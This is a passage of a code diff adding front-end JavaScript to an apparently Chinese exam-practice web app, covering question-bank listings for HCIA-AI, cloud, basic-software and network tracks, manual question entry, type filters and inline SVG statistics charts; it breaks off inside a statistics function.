+        chs.forEach(function (c) { (c.items || []).forEach(function (it) { t++; if (o[c.no + "-" + it.no]) n++; }); });
+        var prog = document.getElementById("clProg");
+        if (prog) prog.textContent = "已勾 " + n + " / " + t;
+        var chEl = ck.closest ? ck.closest(".cl-ch") : null;
+        if (chEl) {
+          var em = chEl.querySelector(".cl-hd em");
+          var items = chEl.querySelectorAll(".cl-item").length;
+          var cnt = chEl.querySelectorAll(".cl-item.on").length;
+          if (em) em.textContent = cnt + " / " + items;
+        }
+      }
+    });
+  }
+
+  function quickOpen() {
+    var st = document.getElementById("quickStage");
+    if (!st) return;
+    var cl = document.getElementById("cloudStage");
+    if (cl) cl.hidden = true;
+    st.hidden = false;
+    document.body.style.overflow = "hidden";
+    document.getElementById("qkCount").textContent = "已录 " + cloudBank().questions.length + " 题";
+    var el = document.getElementById("qkStem");
+    if (el) el.focus();
+  }
+
+  function quickCloseFn() {
+    var st = document.getElementById("quickStage");
+    if (st) st.hidden = true;
+    document.body.style.overflow = "";
+    renderBanks();
+  }
+
+  function quickSave() {
+    var stem = (document.getElementById("qkStem").value || "").trim();
+    var type = document.getElementById("qkType").value;
+    var vals = ["qkA", "qkB", "qkC", "qkD"].map(function (id) {
+      return (document.getElementById(id).value || "").trim();
+    }).filter(Boolean);
+    if (!stem) { qkMsg("题干还没填"); return; }
+    if (type === "j" && !vals.length) vals = ["正确", "错误"];
+    if (vals.length < 2) { qkMsg("至少填两个选项，判断题可以整排留空"); return; }
+    var cb = cloudBank();
+    cb.questions.push({
+      id: 950000 + cb.questions.length, b: "cloud", bn: cb.name, no: cb.questions.length + 1,
+      t: type, q: stem, o: vals, a: [], topic: "云赛道", tier: "g"
+    });
+    persist();
+    document.getElementById("qkStem").value = "";
+    ["qkA", "qkB", "qkC", "qkD"].forEach(function (id) { document.getElementById(id).value = ""; });
+    document.getElementById("qkCount").textContent = "已录 " + cb.questions.length + " 题";
+    qkMsg("已存第 " + cb.questions.length + " 题 · 继续抄下一道");
+    document.getElementById("qkStem").focus();
+  }
+
+  function renderMapEntry() {
+    var el = document.getElementById("cloudMapEntry");
+    if (!el) return;
+    var d = DATA.cloud || {};
+    if (!d.chapters) { el.hidden = true; return; }
+    el.hidden = false;
+    var sum = d.chapters.map(function (c) { return c.name + " " + c.count; }).join(" · ");
+    el.innerHTML = '<div><b>云赛道学习地图 · 另一件事</b><span>' +
+      esc(String(d.total_items || 60)) + " 条资源 / 去重 " + esc(String(d.distinct_items || "")) +
+      (d.distinct_courses ? "（课程 " + esc(String(d.distinct_courses)) + " + 链接 " + esc(String(d.distinct_links)) + "）" : "") +
+      " · 7 关：" + esc(sum) + "。这是平台的资源清单，不是题；勾选记在本机，可随云同步走。</span></div>" +
+      '<button class="btn-line" data-map="cloud">打开地图</button>';
+    var btn = el.querySelector("[data-map]");
+    if (btn) btn.addEventListener("click", function () { openCloud(); });
+  }
+
+  function seedTip() {
+    quickOpen();
+  }
+
+  function caseOf(b) {
+    if (b.key === "netbank") return "D";
+    if (b.key === "basesw") return "C";
+    if (b.seed || b.key === "cloudpub" || b.key === "cloud" || b.key === "cloudprov" ||
+      b.key === "cloudexam") return "B";
+    return "A";
+  }
+
+  function bankRow(b) {
+      if (b.seed) {
+        return '<tr class="bank seed" data-bank="cloud" data-seed="cloud">' +
+          '<td><div class="lib-name">' + esc(b.name) + '<span class="imp-tag">待录入</span><span>考场抄录 · 题干与选项自录 · 判卷走自判</span></div></td>' +
+          '<td><span class="num">—</span></td>' +
+          '<td><span class="num">0</span></td>' +
+          '<td><div class="tierline"><em>平台不给逐题答案 · 判对判错自己定</em></div></td>' +
+          '<td><button class="go ghost" data-seed="cloud">录题</button></td></tr>';
+      }
+      var typed = [b.s ? "单选 " + b.s : "", b.m ? "多选 " + b.m : "", b.j ? "判断 " + b.j : "",
+        b.f ? "填空 " + b.f : ""].filter(Boolean).join(" · ");
+      var isCloudSeeded = b.custom && b.key === "cloud";
+      var tag = b.custom ? '<span class="imp-tag">' + (isCloudSeeded ? "考场" : "本地") + '</span>' : '';
+      var sub = b.custom ? (isCloudSeeded ? "考场抄录 · 答案自判" : "本机导入 · 仅此设备可见")
+        : (b.key === "cloudexam" ? "官方平台逐题判分 · 3 场实考取最佳 · 57 对 3 待核"
+          : b.key === "cloudpub" ? "公开问卷原文 · 平台没给答案 · 走自判"
+          : b.key === "cloudprov" ? "省赛题库 docx · 答案随题给出 · 原卷没写的走自判"
+            : b.key === "basesw" ? "基础软件赛道 · 与云赛道分列"
+              : b.key === "netbank" ? "网络赛道 · 数通 DCN 安全方向 · 答案随题给出"
+                : "采集于公开模拟考试页 · 答案同源");
+      var bars = "";
+      if (b.g + b.y + b.r > 0) {
+        var total = b.g + b.y + b.r;
+        bars = '<div class="bars">' +
+          '<i style="width:' + (b.g / total * 100) + '%;background:var(--g)"></i>' +
+          '<i style="width:' + (b.y / total * 100) + '%;background:var(--y)"></i>' +
+          '<i style="width:' + (b.r / total * 100) + '%;background:var(--r)"></i></div>';
+      }
+      var tiers = b.g + b.y + b.r > 0
+        ? '<div class="tierline"><em><i class="dot g"></i>综合常规 ' + b.g + '</em><em><i class="dot y"></i>细节易错 ' + b.y + '</em><em><i class="dot r"></i>低频 ' + b.r + '</em></div>'
+        : '<div class="tierline"><em>自建题库</em></div>';
+      return '<tr class="bank" data-bank="' + esc(b.key) + '">' +
+        '<td><div class="lib-name">' + esc(b.name) + tag + '<span>' + sub + '</span></div></td>' +
+        '<td><span class="num">' + esc(typed || "—") + '</span></td>' +
+        '<td><span class="num">' + b.n + '</span></td>' +
+        '<td>' + tierTxt(b) + tiers + '</td>' +
+        '<td><div class="row" style="gap:6px">' +
+        '<button class="go" data-start="' + esc(b.key) + '">进入</button></div></td></tr>';
+  }
+
+  function renderBanks() {
+    var rows = document.getElementById("bankRows");
+    if (!rows) return;
+    var list = bankList();
+    var gA = [], gB = [], gC = [], gD = [];
+    list.forEach(function (b) {
+      var c = caseOf(b);
+      (c === "B" ? gB : c === "C" ? gC : c === "D" ? gD : gA).push(b);
+    });
+    var nA = 0, kB = 0;
+    gA.forEach(function (b) { nA += b.n; });
+    gB.forEach(function (b) { if (b.n > 0) kB++; });
+    var headA = '<tr class="casehdr"><td colspan="5"><b>第一例 · HCIA-AI 方向</b>' +
+      '<span>' + gA.length + ' 套子库 · ' + nA + ' 题 · 同一采集批次，答案同源</span></td></tr>';
+    var headB = gB.length ? ('<tr class="casehdr"><td colspan="5"><b>第二例 · 云赛道</b>' +
+      '<span>官方平台判分真题 60 题（53 对 7 错）· 省赛题库 459 · 公开练习卷 ' + (function () {
+        var n = 0; gB.forEach(function (b) { if (b.key === "cloudpub") n += b.n; }); return n;
+      })() + ' 题（平台没给答案，自判）· 考场抄录占位 · 学习地图单列在下面</span></td></tr>') : "";
+    var headC = gC.length ? ('<tr class="casehdr"><td colspan="5"><b>第三例 · 基础软件赛道</b>' +
+      '<span>openEuler / PostgreSQL 方向 ' + gC.reduce(function (a, b) { return a + b.n; }, 0) +
+      ' 题 · 与云赛道不是同一条赛道，答案随题给出</span></td></tr>') : "";
+    var headD = gD.length ? ('<tr class="casehdr"><td colspan="5"><b>第四例 · 网络赛道</b>' +
+      '<span>数通 DCN 安全方向 ' + gD.reduce(function (a, b) { return a + b.n; }, 0) +
+      ' 题 · 安全 / 无线 / 路由交换，答案随题给出</span></td></tr>') : "";
+    rows.innerHTML = headA + gA.map(bankRow).join("") + headB + gB.map(bankRow).join("") +
+      headC + gC.map(bankRow).join("") + headD + gD.map(bankRow).join("");
+    Array.prototype.forEach.call(rows.querySelectorAll("[data-start]"), function (btn) {
+      btn.addEventListener("click", function (ev) { ev.stopPropagation(); openDrill(btn.getAttribute("data-start"), "seq"); });
+    });
+    Array.prototype.forEach.call(rows.querySelectorAll("[data-seed]"), function (btn) {
+      btn.addEventListener("click", function (ev) { ev.stopPropagation(); seedTip(); });
+    });
+    Array.prototype.forEach.call(rows.querySelectorAll("[data-map]"), function (btn) {
+      btn.addEventListener("click", function (ev) { ev.stopPropagation(); if (btn.tagName === "TR") openCloud(); else openCloud(); });
+    });
+    Array.prototype.forEach.call(rows.querySelectorAll("tr.bank"), function (tr) {
+      tr.addEventListener("click", function () {
+        if (tr.getAttribute("data-map")) { openCloud(); return; }
+        openDrill(tr.getAttribute("data-bank"), "seq");
+      });
+    });
+    var ca = document.getElementById("mCaseA");
+    if (ca) {
+      var aN = 0, aK = 0;
+      list.forEach(function (b) { if (caseOf(b) === "A") { aN += b.n; aK++; } });
+      ca.textContent = aK + " 库 · " + aN + " 题";
+    }
+    var cbEl = document.getElementById("mCaseB");
+    if (cbEl) {
+      var bN = 0, bK = 0, bSeed = 0;
+      list.forEach(function (b) {
+        if (caseOf(b) !== "B") return;
+        if (b.seed) { bSeed++; return; }
+        if (!b.n) return;  // 空的自建库不算一库
+        bN += b.n; bK++;
+      });
+      cbEl.textContent = bK + " 库 · " + bN + " 题" + (bSeed ? " · 考场占位 " + bSeed : "");
+    }
+    var ccEl = document.getElementById("mCaseC");
+    if (ccEl) {
+      var cN = 0, cK = 0;
+      list.forEach(function (b) { if (caseOf(b) === "C" && b.n) { cN += b.n; cK++; } });
+      ccEl.textContent = cK ? (cK + " 库 · " + cN + " 题") : "0 库";
+    }
+    var cdEl = document.getElementById("mCaseD");
+    if (cdEl) {
+      var dN = 0, dK = 0;
+      list.forEach(function (b) { if (caseOf(b) === "D" && b.n) { dN += b.n; dK++; } });
+      cdEl.textContent = dK ? (dK + " 库 · " + dN + " 题") : "0 库";
+    }
+    var csEl = document.getElementById("collectStat");
+    if (csEl) {
+      var total = Q.length;
+      var fills = Q.filter(isFill).length;
+      var selfN = Q.filter(noKey).length;
+      var autoN = total - selfN;
+      var pct = total ? Math.round(autoN / total * 100) : 0;
+      var cell = function (t, v) {
+        return '<div class="cs-cell"><div class="t">' + t + '</div><div class="v">' + v + "</div></div>";
+      };
+      csEl.innerHTML =
+        cell("总题数", total) +
+        cell("带参考答案", autoN) +
+        cell("无答案 · 自判", selfN) +
+        cell("覆盖率", pct + "%");
+    }
+    renderExamCard();
+    renderMockEntry();
+    renderMapEntry();
+  }
+  function tierTxt() { return ""; }
+
+  /* ---------- 做题台 ---------- */
+  var S = { items: [], i: 0, bank: "hcia", sub: "all", mode: "seq", ghosted: false, filter: "all", type: "all", recite: false, qa: false, draft: {}, selfJudge: null, verifyMode: false, metaOpen: false, histId: null };
+
+  function byId(id) { return Q.filter(function (q) { return q.id === id; })[0]; }
+
+  function bankName(key) {
+    var l = bankList().filter(function (b) { return b.key === key; })[0];
+    if (l && l.name) return l.name;
+    var hit = Q.filter(function (q) { return q.b === key; })[0];
+    return (hit && hit.bn) || key;
+  }
+
+  function buildItems(bank, mode, ignoreType) {
+    var all = [];
+    if (bank === "all") {
+      all = Q.slice();
+      store.custom.forEach(function (cb) { all = all.concat(cb.questions); });
+    } else if (bank.indexOf("case:") === 0) {
+      all = buildCaseItems(bank.slice(5), S.sub);
+    } else {
+      var custom = store.custom.filter(function (c) { return c.key === bank; })[0];
+      all = custom ? custom.questions.slice() : Q.filter(function (q) { return q.b === bank; });
+    }
+    if (mode === "wrong") {
+      var ids = store.wrong.slice();
+      all = all.filter(function (q) { return ids.indexOf(q.id) > -1; });
+    }
+    if (mode === "hard") {
+      all = all.filter(function (q) { return q.tier === "y" || q.tier === "r"; });
+    }
+    if (mode === "due") {
+      var now = Date.now();
+      all = all.filter(function (q) {
+        var sc = store.sched[q.id];
+        return sc && sc.s > 0 && sc.s < 4 && sc.next <= now;
+      });
+    }
+    if (!ignoreType && S.type && S.type !== "all") {
+      all = all.filter(function (q) { return q.t === S.type; });
+    }
+    if (mode === "rand") {
+      for (var i = all.length - 1; i > 0; i--) {
+        var j = Math.floor(Math.random() * (i + 1));
+        var t = all[i]; all[i] = all[j]; all[j] = t;
+      }
+    }
+    return all;
+  }
+
+  /* ---------- 例（case）：首页入口 → 例详情 ---------- */
+  var CASES = {
+    A: {name: "第一例 · HCIA-AI", sub: "基础 · RAG · 技术链 · Agent",
+        banks: ["hcia", "rag", "chain", "agent"], tracks: ["general"]},
+    B: {name: "第二例 · 云赛道", sub: "省初赛真卷 · 省复赛样卷 · 省赛题库 · 考场实测",
+        banks: ["cloudexam", "cloudfinal", "cloudprov", "cloudpub", "cloud"], tracks: ["cloud", "general"]},
+    C: {name: "第三例 · 基础软件", sub: "openEuler · PostgreSQL",
+        banks: ["basesw"], tracks: ["general"]},
+    D: {name: "第四例 · 网络赛道", sub: "数通 DCN · 安全方向",
+        banks: ["netbank"], tracks: ["net", "general"]},
+  };
+
+  /* 上传套：每一次上传的习题集单列一套、单列一库，可单独搜、单独练，不并进上面的赛道例 */
+  var SETS = (DATA.sets || []);
+  function setMeta(key) {
+    return SETS.filter(function (s) { return s.key === key; })[0] || null;
+  }
+  if (SETS.length) {
+    CASES.E = {name: "第五例 · 我的上传", sub: "每一次上传单列一套 · 单独搜 · 单独练",
+               banks: SETS.map(function (s) { return s.key; }), tracks: ["general"]};
+  }
+
+  function buildCaseItems(ck, sub) {
+    var all = [];
+    CASES[ck].banks.forEach(function (bk) {
+      if (sub && sub !== "all" && bk !== sub) return;
+      var custom = store.custom.filter(function (c) { return c.key === bk; })[0];
+      if (custom) all = all.concat(custom.questions);
+      else all = all.concat(Q.filter(function (q) { return q.b === bk; }));
+    });
+    return all;
+  }
+
+  /* 分库条上的短名：全名太长会把条撑爆，按语义收成常住叫法 */
+  function shortBankName(key) {
+    if (key === "basesw") return "基础软件";
+    var sm = setMeta(key);
+    if (sm) {
+      var sn = sm.name.replace(/\s*[（(].*$/, "");
+      return sn.length > 14 ? sn.slice(0, 13) + "…" : sn;
+    }
+    var n = bankName(key) || key;
+    var rules = [
+      [/复赛|决赛/, "省复赛样卷"],
+      [/初赛/, "省赛初赛真卷"],
+      [/公开练习|公开问卷/, "公开练习卷"],
+      [/考场抄录/, "考场抄录"],
+      [/省赛题库/, "省赛题库"],
+      [/基础软件/, "基础软件"],
+      [/网络赛道/, "网络赛道"],
+      [/RAG/i, "RAG 与 DeepSeek"],
+      [/技术链/, "技术链与实践"],
+      [/Agent/i, "AI Agent"],
+      [/HCIA/i, "HCIA-AI"]
+    ];
+    for (var i = 0; i < rules.length; i++) if (rules[i][0].test(n)) return rules[i][1];
+    return n.length > 16 ? n.slice(0, 15) + "…" : n;
+  }
+
+  /* 例内分库条：每库单独一个入口，题数直接摆出来，来源不再糊成一条 */
+  function renderBankBar(ck) {
+    var bar = document.getElementById("bankBar");
+    if (!bar) return;
+    if (!ck) { bar.hidden = true; bar.innerHTML = ""; return; }
+    /* 简洁档：这套题只有一个分库时，「分库」整行没得选，直接不占地方 */
+    if (SET.lean) {
+      var live = 0;
+      CASES[ck].banks.forEach(function (bk) { if (buildCaseItems(ck, bk).length) live++; });
+      if (live <= 1) { bar.hidden = true; bar.innerHTML = ""; return; }
+    }
+    bar.hidden = false;
+    var allItems = buildCaseItems(ck, "all"), total = allItems.length, exAll = 0;
+    allItems.forEach(function (x) { if (x.ex && x.ex.w) exAll++; });
+    var html = '<span class="bklab">分库</span>' +
+      '<button class="bkchip' + (S.sub === "all" ? " on" : "") + ' mix" data-sub="all">' +
+      '全部<b>' + total + '</b>' + (exAll ? '<i class="bkex">精' + exAll + '</i>' : '') + '</button>';
+    CASES[ck].banks.forEach(function (bk) {
+      var list = buildCaseItems(ck, bk), n = list.length;
+      if (!n) return;
+      var ex = 0;
+      list.forEach(function (x) { if (x.ex && x.ex.w) ex++; });
+      html += '<button class="bkchip' + (S.sub === bk ? " on" : "") + '" data-sub="' + esc(bk) + '"' +
+        ' title="' + esc(shortBankName(bk) + '：' + n + ' 题，其中 ' + ex + ' 题有逐题精讲解析') + '">' +
+        esc(shortBankName(bk)) + '<b>' + n + '</b>' + (ex ? '<i class="bkex">精' + ex + '</i>' : '') + '</button>';
+    });
+    bar.innerHTML = html;
+  }
+
+  function switchSub(bk) {
+    var ck = (S.bank.indexOf("case:") === 0) ? S.bank.slice(5) : null;
+    if (!ck) return;
+    S.sub = bk;
+    S.items = typeScopeItems();
+    S.i = 0; S.ghosted = false; S.selfJudge = null;
+    clearNextTimer();
+    var jb = document.getElementById("judgeBox"); if (jb) { jb.hidden = true; jb.className = "judgebox"; }
+    renderBankBar(ck);
+    renderTypeBar();
+    var title = document.getElementById("stageBank");
+    if (title) title.textContent = CASES[ck].name + (bk === "all" ? "" : " · " + shortBankName(bk)) +
+      (S.type === "all" ? "" : " · " + (TYPE[S.type] || "") + "专练");
+    renderAll();
+  }
+
+  /* ---------- 题型：先分好类，再按题型单独抽成一套 ----------
+     scope 是"当前库 + 当前模式"的全部题（不受题型影响），题型条与统计都从它算，
+     这样题型数量始终是全量口径，不会被上一次的筛选越筛越少。 */
+  var TYPE_ORDER = ["s", "m", "j", "f"];
+  function typeScopeItems(raw) {
+    if ((S.bank || "").indexOf("case:") === 0) {
+      var arr = buildCaseItems(S.bank.slice(5), S.sub);
+      if (!raw && S.type && S.type !== "all") {
+        arr = arr.filter(function (q) { return q.t === S.type; });
+      }
+      return arr;
+    }
+    return buildItems(S.bank, S.mode, raw);
+  }
+
+  function typeCounts() {
+    var pool = typeScopeItems(true), cnt = { s: 0, m: 0, j: 0, f: 0 };
+    pool.forEach(function (q) { if (cnt[q.t] !== undefined) cnt[q.t]++; });
+    return { total: pool.length, cnt: cnt };
+  }
+
+  function renderTypeBar() {
+    var bar = document.getElementById("typeBar");
+    if (!bar) return;
+    var st = typeCounts(), cnt = st.cnt;
+    if (!st.total) { bar.hidden = true; bar.innerHTML = ""; return; }
+    var html = '<span class="bklab">题型</span>' +
+      '<button class="bkchip' + (!S.type || S.type === "all" ? " on" : "") + '" data-qt="all" ' +
+      'title="不按题型切，整卷混着做">全部<b>' + st.total + '</b></button>';
+    TYPE_ORDER.forEach(function (t) {
+      if (!cnt[t]) return;
+      html += '<button class="bkchip' + (S.type === t ? " on" : "") + '" data-qt="' + t + '" ' +
+        'title="' + (TYPE[t] || t) + '专练：只抽这一种题型，成一套连着做">' +
+        (TYPE[t] || t) + '<b>' + cnt[t] + '</b></button>';
+    });
+    bar.hidden = false;
+    bar.innerHTML = html;
+  }
+
+  function applyType(t) {
+    S.type = t || "all";
+    markTypes();
+    S.items = typeScopeItems();
+    S.i = 0; S.ghosted = false; S.selfJudge = null;
+    clearNextTimer();
+    var jb = document.getElementById("judgeBox"); if (jb) { jb.hidden = true; jb.className = "judgebox"; }
+    renderTypeBar();
+    /* 标题跟着题型走：切到哪种就把后缀换成哪种，回「全部」就去掉后缀 */
+    var hd = document.getElementById("stageBank");
+    if (hd) {
+      hd.textContent = hd.textContent.replace(/ · (单选|多选|判断|填空)专练$/, "") +
+        (S.type === "all" ? "" : " · " + (TYPE[S.type] || "") + "专练");
+    }
+    if (S.items.length) {
+      renderAll();
+      flashNav((S.type === "all" ? "全部题型" : (TYPE[S.type] || S.type) + "专练") + " · 共 " + S.items.length + " 题");
+    } else {
+      renderAll();
+      flashNav("这个范围里没有" + (TYPE[S.type] || "") + "题");
+    }
+  }
+
+  function openCase(ck, type) {
+    var st = document.getElementById("stage");
+    if (!st || !CASES[ck]) return;
+    S.bank = "case:" + ck; S.sub = "all"; S.mode = "seq"; S.i = 0; S.ghosted = false;
+    S.recite = false; S.qa = false; S.selfJudge = null;
+    S.type = (type && TYPE[type]) ? type : "all"; markTypes(); clearNextTimer();
+    S.items = typeScopeItems();
+    /* 每进一套题就记一条场次，便于事后精确删 */
+    S.histId = pushHist({
+      bank: "case:" + ck, mode: "seq", type: S.type,
+      title: CASES[ck].name + (S.type === "all" ? "" : " · " + TYPE[S.type]),
+      total: S.items.length
+    });
+    st.hidden = false;
+    document.body.style.overflow = "hidden";
+    document.getElementById("stageBank").textContent = CASES[ck].name + (S.type === "all" ? "" : " · " + TYPE[S.type] + "专练");
+    var jb = document.getElementById("judgeBox"); if (jb) { jb.hidden = true; jb.className = "judgebox"; }
+    switchCaseTab("drill");
+    renderBankBar(ck);
+    renderTypeBar();
+    renderAll();
+    renderCaseResources(ck);
+    renderCaseStats(ck);
+  }
+
+  function switchCaseTab(tab) {
+    var st = document.getElementById("stage");
+    st.setAttribute("data-ctab", tab);
+    document.querySelectorAll("#caseTabs .ctab").forEach(function (b) {
+      b.classList.toggle("on", b.getAttribute("data-ctab") === tab);
+    });
+    // 统计页每次都重算：答完题切回来看的必须是最新数字
+    if (tab === "stat") {
+      var ck = (S.bank || "").indexOf("case:") === 0 ? S.bank.slice(5) : null;
+      if (ck) renderCaseStats(ck);
+    }
+  }
+
+  var CASE_ORDER = {A: 1, B: 2, C: 3, D: 4, E: 5};
+  function renderCaseEntries() {
+    var el = document.getElementById("caseEntries");
+    if (!el) return;
+    el.innerHTML = Object.keys(CASES).map(function (ck) {
+      var meta = CASES[ck], items = buildCaseItems(ck);
+      return '<div class="case-card">' +
+        '<div class="cc-no">0' + CASE_ORDER[ck] + ' / CASE</div>' +
+        '<div class="cc-name">' + esc(meta.name) + '</div>' +
+        '<div class="cc-sub">' + esc(meta.sub) + '</div>' +
+        '<div class="cc-banks">' + meta.banks.map(function (bk) {
+          var n = buildCaseItems(ck, bk).length;
+          if (!n) return '';
+          var sm = setMeta(bk);
+          return '<span class="ccbk"' + (sm ? ' title="' + esc(sm.source + " · 上传于 " + sm.uploaded) + '"' : '') + '>' +
+            esc(shortBankName(bk)) + (sm ? '<i class="ccdate">' + esc(sm.uploaded.slice(5)) + '</i>' : '') +
+            '<b>' + n + '</b></span>';
+        }).join("") + '</div>' +
+        '<div class="cc-types">' + (function () {
+          var tc = { s: 0, m: 0, j: 0, f: 0 };
+          items.forEach(function (x) { if (tc[x.t] !== undefined) tc[x.t]++; });
+          var out = TYPE_ORDER.filter(function (t) { return tc[t] > 0; }).map(function (t) {
+            return '<button class="ctype" data-case-type="' + ck + ':' + t + '" ' +
+              'title="只做本例的' + TYPE[t] + '题，单独成一套">' + TYPE[t] + '<b>' + tc[t] + '</b></button>';
+          }).join("");
+          return out ? '<span class="ctl">题型专练</span>' + out : "";
+        })() + '</div>' +
+        '<div class="cc-meta"><b>' + items.length + '</b><span>题 · ' +
+        (ck === "E" ? SETS.length + ' 套，按套单独进' : meta.banks.length + ' 库，分库进') + '</span></div>' +
+        '<button class="cc-go" data-case="' + ck + '">进入</button></div>';
+    }).join("");
+  }
+
+  var RES_KIND = {link: "链接", lab: "实验手册", doc: "文档", img: "图片题库"};
+  function renderCaseResources(ck) {
+    var panel = document.getElementById("caseResPanel");
+    var items = ((DATA.resources || {}).items || []).filter(function (r) {
+      return CASES[ck].tracks.indexOf(r.track) > -1;
+    });
+    panel.innerHTML = '<h3>' + esc(CASES[ck].name) + ' · 资源（' + items.length + '）</h3>' +
+      '<div class="cc-resgrid">' + items.map(function (r) {
+        var link = r.url ? '<a href="' + esc(r.url) + '" target="_blank" rel="noopener noreferrer">' +
+          esc(r.url) + '</a>' : '';
+        return '<div class="cc-resitem"><div class="k">' + (RES_KIND[r.kind] || r.kind) +
+          ' · ' + esc(r.track) + '</div><div class="t">' + esc(r.title) + '</div>' +
+          (r.desc ? '<div class="d">' + esc(r.desc) + '</div>' : '') + link + '</div>';
+      }).join("") + '</div>';
+  }
+
+  /* ---------- 图表：纯内联 SVG，无依赖、离线可看 ---------- */
+  var CH = ["#0E5A46", "#3F7D64", "#6E9C84", "#A6C1B2", "#C9A227", "#B4593F", "#5B6B8C", "#8A6FA8"];
+  function pctOf(a, b) { return b ? Math.round(a / b * 100) : 0; }
+  function shortLab(s, n) { s = String(s || "未归类"); return s.length > (n || 12) ? s.slice(0, n || 12) + "…" : s; }
+
+  function chartCard(title, sub, svg, foot) {
+    return '<div class="cc-chart"><div class="cc-ch-head"><b>' + esc(title) + '</b>' +
+      (sub ? '<span>' + esc(sub) + '</span>' : '') + '</div>' + svg +
+      (foot ? '<div class="cc-ch-foot">' + foot + '</div>' : '') + '</div>';
+  }
+
+  function svgDonut(parts, centerLab, centerSub) {
+    var cx = 88, cy = 88, r = 58, sw = 20, C = 2 * Math.PI * r, tot = 0, off = 0;
+    parts.forEach(function (p) { tot += p.v; });
+    var seg = "";
+    parts.forEach(function (p, k) {
+      if (!p.v) return;
+      var len = tot ? p.v / tot * C : 0;
+      seg += '<circle cx="' + cx + '" cy="' + cy + '" r="' + r + '" fill="none" stroke="' + (p.c || CH[k % CH.length]) +
+        '" stroke-width="' + sw + '" stroke-dasharray="' + Math.max(0, len - 1.4).toFixed(2) + ' ' + (C - len + 1.4).toFixed(2) +
+        '" stroke-dashoffset="' + (-off).toFixed(2) + '" transform="rotate(-90 ' + cx + ' ' + cy + ')"/>';
+      off += len;
+    });
+    var leg = parts.map(function (p, k) {
+      return '<g transform="translate(178,' + (30 + k * 23) + ')">' +
+        '<rect width="8" height="8" rx="2" fill="' + (p.c || CH[k % CH.length]) + '"/>' +
+        '<text x="14" y="8" font-size="11.5" fill="var(--sub)">' + esc(p.lab) + '</text>' +
+        '<text x="196" y="8" font-size="11.5" fill="var(--ink)" text-anchor="end">' + p.v + '</text>' +
+        '<text x="240" y="8" font-size="10.5" fill="var(--mute)" text-anchor="end">' + pctOf(p.v, tot) + '%</text></g>';
+    }).join("");
+    return '<svg viewBox="0 0 430 176" class="chart-svg" role="img">' + seg +
+      '<text x="' + cx + '" y="' + (cy - 1) + '" text-anchor="middle" font-size="24" font-weight="700" fill="var(--ink)">' + esc(String(centerLab)) + '</text>' +
+      '<text x="' + cx + '" y="' + (cy + 17) + '" text-anchor="middle" font-size="10.5" fill="var(--mute)">' + esc(centerSub || "题") + '</text>' +
+      leg + '</svg>';
+  }
+
+  function svgHBars(rows, unit, emptyMsg) {
+    if (!rows.length) return '<div class="cc-ch-empty">' + esc(emptyMsg || "暂无数据") + '</div>';
+    var W = 430, labW = 132, barX = labW + 6, barW = W - barX - 44, rowH = 25, H = rows.length * rowH + 10, max = 1;
+    rows.forEach(function (r) { if (r.v > max) max = r.v; });
+    return '<svg viewBox="0 0 ' + W + ' ' + H + '" class="chart-svg" role="img">' + rows.map(function (r, i) {
+      var y = 6 + i * rowH, w = Math.max(2, r.v / max * barW), c = r.c || CH[i % CH.length];
+      return '<text x="0" y="' + (y + 12) + '" font-size="11.5" fill="var(--sub)">' + esc(shortLab(r.lab, 12)) + '</text>' +
+        '<rect x="' + barX + '" y="' + (y + 3) + '" width="' + barW + '" height="11" rx="3" fill="#EDF1EE"/>' +
+        '<rect x="' + barX + '" y="' + (y + 3) + '" width="' + w.toFixed(1) + '" height="11" rx="3" fill="' + c + '"/>' +
+        '<text x="' + (W - 2) + '" y="' + (y + 12) + '" font-size="11.5" text-anchor="end" fill="var(--ink)">' + r.v + (unit || "") + '</text>';
+    }).join("") + '</svg>';
+  }
+
+  function svgStack(parts) {
+    var W = 430, tot = 0, x = 0;
+    parts.forEach(function (p) { tot += p.v; });
+    tot = tot || 1;
+    var seg = parts.map(function (p, k) {
+      var w = p.v / tot * W, s = "";
+      if (p.v) s = '<rect x="' + x.toFixed(1) + '" y="8" width="' + Math.max(0, w - 1.6).toFixed(1) + '" height="18" rx="3" fill="' + CH[k % CH.length] + '"/>';
+      x += w; return s;
+    }).join("");
+    var leg = parts.map(function (p, k) {
+      return '<span class="cc-lg"><i style="background:' + CH[k % CH.length] + '"></i>' + esc(p.lab) + ' <b>' + p.v + '</b></span>';
+    }).join("");
+    return '<svg viewBox="0 0 430 34" class="chart-svg chart-stack" role="img">' + seg + '</svg><div class="cc-legend">' + leg + '</div>';
+  }
+
+  function svgDays(map, days) {
+    var W = 430, H = 132, padB = 22, n = days.length, gap = 5, bw = (W - 32) / n - gap, max = 1;
+    days.forEach(function (d) { max = Math.max(max, (map[d.k] || {}).n || 0); });
+    var bars = days.map(function (d, i) {
+      var o = map[d.k] || { n: 0, ok: 0 }, x = 8 + i * (bw + gap), hAll = (H - padB - 12) * (o.n / max);
+      var hOk = o.n ? hAll * (o.ok / o.n) : 0;
+      var body = '<rect x="' + x.toFixed(1) + '" y="' + (H - padB - hAll).toFixed(1) + '" width="' + bw.toFixed(1) + '" height="' + hAll.toFixed(1) + '" rx="2" fill="' + CH[3] + '"/>';
+      if (hAll > 0.5) body += '<rect x="' + x.toFixed(1) + '" y="' + (H - padB - hOk).toFixed(1) + '" width="' + bw.toFixed(1) + '" height="' + hOk.toFixed(1) + '" rx="2" fill="' + CH[0] + '"/>';
+      var lab = (i % 3 === 0 || i === n - 1) ? '<text x="' + (x + bw / 2).toFixed(1) + '" y="' + (H - 6) + '" font-size="9.5" text-anchor="middle" fill="var(--mute)">' + esc(d.m + "/" + d.d) + '</text>' : "";
+      return body + lab;
+    }).join("");
+    return '<svg viewBox="0 0 430 ' + H + '" class="chart-svg" role="img">' +
+      '<line x1="8" y1="' + (H - padB) + '" x2="' + (W - 10) + '" y2="' + (H - padB) + '" stroke="#E3E9E5"/>' + bars + '</svg>' +
+      '<div class="cc-legend"><span class="cc-lg"><i style="background:' + CH[3] + '"></i>答题量 <b>' + max + ' 峰值</b></span>' +
+      '<span class="cc-lg"><i style="background:' + CH[0] + '"></i>答对 <b>深色段</b></span></div>';
+  }
+
+  function dayKeys(n) {
+    var out = [], now = new Date();
+    for (var i = n - 1; i >= 0; i--) {
+      var d = new Date(now.getFullYear(), now.getMonth(), now.getDate() - i);
+      out.push({ k: d.getFullYear() + "-" + ("0" + (d.getMonth() + 1)).slice(-2) + "-" + ("0" + d.getDate()).slice(-2), m: d.getMonth() + 1, d: d.getDate() });
+    }
+    return out;
+  }
+
+  function renderCaseStats(ck) {
+    var panel = document.getElementById("caseStatPanel"), items = buildCaseItems(ck), v = DATA.verify || {};
